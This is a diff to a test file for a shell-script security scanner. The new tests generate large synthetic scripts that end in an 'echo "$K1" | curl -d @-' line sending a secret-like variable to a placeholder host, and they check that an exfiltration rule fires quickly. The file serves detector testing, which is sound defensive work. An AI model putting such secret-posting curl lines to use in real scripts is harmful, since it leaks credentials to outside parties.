@@ -277,6 +277,16 @@ def test_b1102_heredoc_and_alias_scans_are_linear():
     flood = "".join(f'K{n}="{_K}"\n' for n in range(3000)) + f'echo "$K1" | curl -d @- {_H}\n'
     analyze_shell(flood, "run.sh")
     assert time.perf_counter() - t0 < 3
+    t0 = time.perf_counter()
+    big = "".join(f'K{n}="{_K}"\n' for n in range(16000)) + f'echo "$K1" | curl -d @- {_H}\n'
+    assert "SHELL_ENV_BODY_EXFIL" in {f.rule for f in analyze_shell(big, "run.sh")}
+    assert time.perf_counter() - t0 < 5
+
+
+def test_b1102_alias_set_has_no_cap():
+    src = "".join(f"A{n}=safe\n" for n in range(200)) + "".join(
+        f'K{n}="{_K}"\n' for n in range(200)) + f'echo "$K199" | curl -d @- {_H}\n'
+    assert "SHELL_ENV_BODY_EXFIL" in _rules(src)
 
 
 def test_b1102_heredoc_after_a_terminated_one_still_warns():
